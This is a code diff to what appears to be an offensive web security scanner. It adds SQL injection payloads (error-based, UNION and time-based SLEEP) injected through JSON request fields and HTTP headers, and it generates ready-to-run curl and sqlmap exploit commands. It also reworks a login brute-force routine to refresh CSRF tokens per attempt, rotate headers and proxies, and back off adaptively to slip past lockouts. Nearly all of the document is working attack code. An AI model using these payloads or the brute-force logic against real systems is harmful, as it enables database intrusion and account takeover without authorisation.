@@ -3662,8 +3662,131 @@ def sqli_scan(url):
         except Exception as _ep:
             info(f"SQLi POST scan: {_ep}")
 
+    # --- v15.1: JSON body injection (REST APIs) ---
     if not _found.is_set():
-        good("No SQL injection detected on tested parameters (GET + POST)")
+        try:
+            import json as _json
+            _JSON_PAYLOADS = [
+                ("'", "error"), ("' OR '1'='1'--", "error"),
+                ("'; SELECT SLEEP(3)--", "time"), ("' UNION SELECT NULL,NULL--", "union"),
+                ("' OR 1=1--", "error"), ("\" OR \"1\"=\"1\"", "error"),
+            ]
+            _JSON_FIELDS = ["id","user","username","email","search","query","name","token"]
+            # Probe for JSON endpoint
+            _safe_json = {f: "test" for f in _JSON_FIELDS[:3]}
+            try:
+                _probe = rpost(url, json=_safe_json, timeout=5)
+                _accepts_json = "application/json" in _probe.headers.get("Content-Type","") \
+                                or _probe.status_code not in (404, 405)
+            except Exception:
+                _accepts_json = True  # try anyway
+
+            if _accepts_json:
+                info("SQLi JSON injection: testing REST API endpoint...")
+                for _jf in _JSON_FIELDS[:5]:
+                    for _pl, _pt in _JSON_PAYLOADS:
+                        if _found.is_set(): break
+                        _body = {_jf: _pl}
+                        try:
+                            if _pt == "time":
+                                _t0j = time.time()
+                                _rj = rpost(url, json=_body, timeout=max(TIMEOUT, 10))
+                                _delj = time.time() - _t0j - _sqli_baseline[0]
+                                if _delj > 2.5:
+                                    _found.set()
+                                    vuln(f"Blind SQLi JSON CONFIRMED field='{_jf}' delay=+{_delj:.1f}s","Critical")
+                                    add("sqli", {"param": f"JSON:{_jf}", "payload": _pl,
+                                        "db_type": "Blind/Time-based/JSON", "confirmed": True, "severity": "Critical",
+                                        "title": f"SQL Injection — JSON Time-based CONFIRMED [{_jf}]",
+                                        "description": f"JSON field '{_jf}' in request body triggers time-based SQLi. Delay: +{_delj:.1f}s above baseline.",
+                                        "recommendation": "Parameterize all database queries. Never interpolate JSON input into SQL.",
+                                        "evidence": f"POST {url} body={{'{_jf}': '{_pl}'}} delayed {_delj:.1f}s",
+                                        "curl_cmd": f"time curl -s -X POST '{url}' -H 'Content-Type: application/json' -d '{_json.dumps(_body)}'",
+                                        "exploit_cmd": f"sqlmap -u '{url}' --data='{_json.dumps(_body)}' --headers='Content-Type: application/json' -p {_jf} --technique=T --batch --dbs"})
+                            else:
+                                _rj = rpost(url, json=_body, timeout=TIMEOUT)
+                                _blw = _rj.text.lower()
+                                for _dbt, _sigs in DB_ERRORS.items():
+                                    for _sg in _sigs:
+                                        if _sg in _blw:
+                                            _found.set()
+                                            vuln(f"SQLi [{_dbt}] JSON CONFIRMED field='{_jf}'","Critical")
+                                            add("sqli", {"param": f"JSON:{_jf}", "payload": _pl,
+                                                "db_type": f"{_dbt}/JSON", "confirmed": True, "severity": "Critical",
+                                                "title": f"SQL Injection — {_dbt} JSON Error-based CONFIRMED [{_jf}]",
+                                                "description": f"JSON field '{_jf}' triggers DB error '{_sg}'. Endpoint: {url}",
+                                                "recommendation": "Parameterize all database queries. Never interpolate JSON input.",
+                                                "evidence": f"Error '{_sg}' in JSON POST response for field '{_jf}'",
+                                                "curl_cmd": f"curl -s -X POST '{url}' -H 'Content-Type: application/json' -d '{_json.dumps(_body)}' | grep -iE 'sql|error|{_sg[:15]}'",
+                                                "exploit_cmd": f"sqlmap -u '{url}' --data='{_json.dumps(_body)}' --headers='Content-Type: application/json' -p {_jf} --batch --dbs"})
+                                            break
+                        except Exception:
+                            pass
+        except Exception as _ejson:
+            info(f"SQLi JSON scan: {_ejson}")
+
+    # --- v15.1: HTTP Header injection (User-Agent, Referer, X-Forwarded-For) ---
+    if not _found.is_set():
+        try:
+            _HDR_PAYLOADS = [
+                ("'", "error"), ("' OR '1'='1'--", "error"),
+                ("'; SELECT SLEEP(3)--", "time"), ("' OR SLEEP(3)--", "time"),
+            ]
+            _HDR_TARGETS = [
+                "User-Agent", "Referer", "X-Forwarded-For",
+                "X-Real-IP", "X-Client-IP", "X-Custom-Header",
+            ]
+            info("SQLi Header injection: testing HTTP headers...")
+            for _hdr in _HDR_TARGETS:
+                for _pl, _pt in _HDR_PAYLOADS:
+                    if _found.is_set(): break
+                    _test_hdrs = {"User-Agent": "Mozilla/5.0", _hdr: _pl}
+                    try:
+                        if _pt == "time":
+                            _t0h = time.time()
+                            _rh = rget(url, timeout=max(TIMEOUT, 10), headers=_test_hdrs)
+                            _delh = time.time() - _t0h - _sqli_baseline[0]
+                            if _delh > 2.5:
+                                _found.set()
+                                vuln(f"Blind SQLi HEADER CONFIRMED header='{_hdr}' delay=+{_delh:.1f}s","Critical")
+                                add("sqli", {"param": f"HEADER:{_hdr}", "payload": _pl,
+                                    "db_type": "Blind/Time-based/Header", "confirmed": True, "severity": "Critical",
+                                    "title": f"SQL Injection — HTTP Header Time-based CONFIRMED [{_hdr}]",
+                                    "description": f"HTTP header '{_hdr}' is logged/processed in SQL without sanitization. Delay: +{_delh:.1f}s",
+                                    "recommendation": "Sanitize all HTTP header values before logging or using in queries. Use parameterized statements.",
+                                    "evidence": f"GET {url} with {_hdr}: {_pl} delayed {_delh:.1f}s above baseline",
+                                    "curl_cmd": f"time curl -s '{url}' -H '{_hdr}: {_pl}'",
+                                    "exploit_cmd": f"sqlmap -u '{url}' --headers='{_hdr}: *' --technique=T --batch --dbs"})
+                        else:
+                            _rh = rget(url, timeout=TIMEOUT, headers=_test_hdrs)
+                            _blwh = _rh.text.lower()
+                            for _dbt, _sigs in DB_ERRORS.items():
+                                for _sg in _sigs:
+                                    if _sg in _blwh:
+                                        # Verify it's not in the clean baseline
+                                        try:
+                                            _bh = rget(url, timeout=TIMEOUT)
+                                            if _sg in _bh.text.lower(): continue
+                                        except Exception:
+                                            pass
+                                        _found.set()
+                                        vuln(f"SQLi [{_dbt}] HEADER CONFIRMED header='{_hdr}'","Critical")
+                                        add("sqli", {"param": f"HEADER:{_hdr}", "payload": _pl,
+                                            "db_type": f"{_dbt}/Header", "confirmed": True, "severity": "Critical",
+                                            "title": f"SQL Injection — {_dbt} Header Error-based CONFIRMED [{_hdr}]",
+                                            "description": f"HTTP header '{_hdr}' triggers DB error '{_sg}'. Header value is used in SQL query unsanitized.",
+                                            "recommendation": "Never use HTTP header values directly in SQL. Sanitize and parameterize.",
+                                            "evidence": f"Error '{_sg}' triggered with {_hdr}: {_pl}",
+                                            "curl_cmd": f"curl -s '{url}' -H '{_hdr}: {_pl}' | grep -iE 'sql|error|{_sg[:15]}'",
+                                            "exploit_cmd": f"sqlmap -u '{url}' --headers='{_hdr}: *' --batch --dbs --level=3"})
+                                        break
+                    except Exception:
+                        pass
+        except Exception as _ehdr:
+            info(f"SQLi Header scan: {_ehdr}")
+
+    if not _found.is_set():
+        good("No SQL injection detected on tested parameters (GET + POST + JSON + Headers)")
     _module_done("sqli")
 
 # ═══ MODULE 13 — XSS (parallel payload testing) ══════════════════
@@ -10540,27 +10663,61 @@ def login_bruteforce_scan(url, combo_file=None, spray_pass=None,
         return r.status_code == 429 or any(x in body for x in LOCKOUT_SIGNALS)
 
     def _try_login(username, password, extra_data=None):
-        """Single login attempt with IP rotation + session rotation"""
+        """Single login attempt — fresh CSRF token + session cookie per request.
+
+        v15.1 fix: CSRF tokens rotate server-side on every GET.  Reusing a
+        single stale token causes all POST attempts to silently fail (server
+        returns 403 / redisplays the form).  We now do:
+          1. GET  login page  → capture Set-Cookie + fresh CSRF token
+          2. POST login form  → carry those session cookies + the new token
+        This correctly mirrors what a real browser does.
+        """
         if found: return False
         try:
-            data = {user_field: username, pass_field: password}
-            if csrf_info and csrf_info[0] and csrf_info[1]:
-                data[csrf_info[0]] = csrf_info[1]
-            if extra_data:
-                data.update(extra_data)
             hdrs = _rotated_headers()
-            # fresh session per attempt
+            # Fresh session keeps cookies across GET→POST
             s = requests.Session()
+            s.verify = False
             if PROXY:
                 s.proxies = {"http": PROXY, "https": PROXY}
+
+            # ── Step 1: GET the login page → fresh CSRF token + session cookie ──
+            fresh_csrf_field = csrf_info[0] if csrf_info else None
+            fresh_csrf_val   = csrf_info[1] if csrf_info else None
+            try:
+                _g = s.get(login_url, timeout=8, headers=hdrs, allow_redirects=True)
+                if csrf_info and csrf_info[0]:
+                    # Re-extract CSRF from the freshly loaded page
+                    _cm = re.search(
+                        r'<input[^>]+name=["\']([^"\']*(?:csrf|token|_token|nonce|authenticity)[^"\']*)["\'][^>]+value=["\']([^"\']+)["\']'
+                        r'|<input[^>]+value=["\']([^"\']+)["\'][^>]+name=["\']([^"\']*(?:csrf|token|_token|nonce|authenticity)[^"\']*)["\']',
+                        _g.text, re.I)
+                    if _cm:
+                        _cg = _cm.groups()
+                        fresh_csrf_field = _cg[0] or _cg[3]
+                        fresh_csrf_val   = _cg[1] or _cg[2]
+            except Exception:
+                pass  # network hiccup — fall through with whatever we have
+
+            # ── Step 2: POST with session cookies + fresh token ──
+            data = {user_field: username, pass_field: password}
+            if fresh_csrf_field and fresh_csrf_val:
+                data[fresh_csrf_field] = fresh_csrf_val
+            if extra_data:
+                data.update(extra_data)
+
             r = s.post(login_url, data=data, timeout=10,
-                       headers=hdrs, allow_redirects=True,
-                       verify=False)
+                       headers=hdrs, allow_redirects=True)
+
+            # ── Lockout / rate-limit detection with adaptive backoff ──
             if _check_lockout(r):
                 lockout_count[0] += 1
-                if lockout_count[0] >= 2:
-                    warn(f"Account lockout detected after attempt — stopping brute-force")
+                if lockout_count[0] >= 3:
+                    warn("Account lockout / rate-limit detected — stopping brute-force")
                     return "LOCKOUT"
+                # Adaptive back-off: wait longer on each lockout signal
+                time.sleep(2.0 * lockout_count[0])
+
             if _is_success(r, baseline_status, baseline_size, baseline_url):
                 return True
         except Exception:
